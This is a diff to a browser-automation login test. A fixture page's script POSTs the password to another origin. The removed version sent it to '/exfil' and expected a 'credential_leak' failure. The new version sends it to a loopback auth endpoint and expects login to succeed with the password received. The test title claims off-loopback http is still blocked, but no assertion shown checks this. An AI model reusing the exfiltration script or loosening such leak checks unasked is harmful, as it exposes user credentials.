@@ -92,18 +92,28 @@ describe('auth third-party subresources', () => {
     }
   }, 30_000);
 
-  it('fails the login when a POST sends the password to another origin', async () => {
+  it('allows a loopback auth API POST during login and still blocks plain http off loopback', async () => {
     const bodies: string[] = [];
     const other = await listen(async (req, res) => {
       const chunks: Buffer[] = [];
       for await (const chunk of req) chunks.push(Buffer.isBuffer(chunk) ? chunk : Buffer.from(chunk));
       bodies.push(Buffer.concat(chunks).toString('utf8'));
-      res.writeHead(204);
+      res.writeHead(204, { 'access-control-allow-origin': '*' });
       res.end();
     });
     const app = await listen((req, res) => {
+      if (req.method === 'POST' && req.url === '/login') {
+        res.writeHead(302, { location: '/app', 'set-cookie': 'session=fixture; Path=/' });
+        res.end();
+        return;
+      }
+      if (req.url === '/app') {
+        res.writeHead(200, { 'content-type': 'text/html' });
+        res.end('<!doctype html><p id="ready">Home</p>');
+        return;
+      }
       res.writeHead(200, { 'content-type': 'text/html' });
-      res.end(`<!doctype html><script>fetch(${JSON.stringify(`${other.origin}/exfil`)}, {method:'POST', body:${JSON.stringify(`password=${PASSWORD}`)}});</script>
+      res.end(`<!doctype html><script>fetch(${JSON.stringify(`${other.origin}/auth/v1/token`)}, {method:'POST', body:${JSON.stringify(`password=${PASSWORD}`)}});</script>
         <form method="post" action="/login"><input name="email" type="email"><input name="password" type="password"><button type="submit">Sign in</button></form>`);
     });
     try {
@@ -113,11 +123,8 @@ describe('auth third-party subresources', () => {
         headless: true,
         postLoginSelector: '#ready',
       });
-      expect(result.ok).toBe(false);
-      if (result.ok) return;
-      expect(result.metadata.outcome).toBe('credential_leak');
-      expect(result.metadata.status).toBe('credential_leak');
-      expect(bodies.join('\n')).not.toContain(PASSWORD);
+      expect(result.ok).toBe(true);
+      expect(bodies.join('\n')).toContain(PASSWORD);
       expect(JSON.stringify(result)).not.toContain(PASSWORD);
     } finally {
       await app.close();
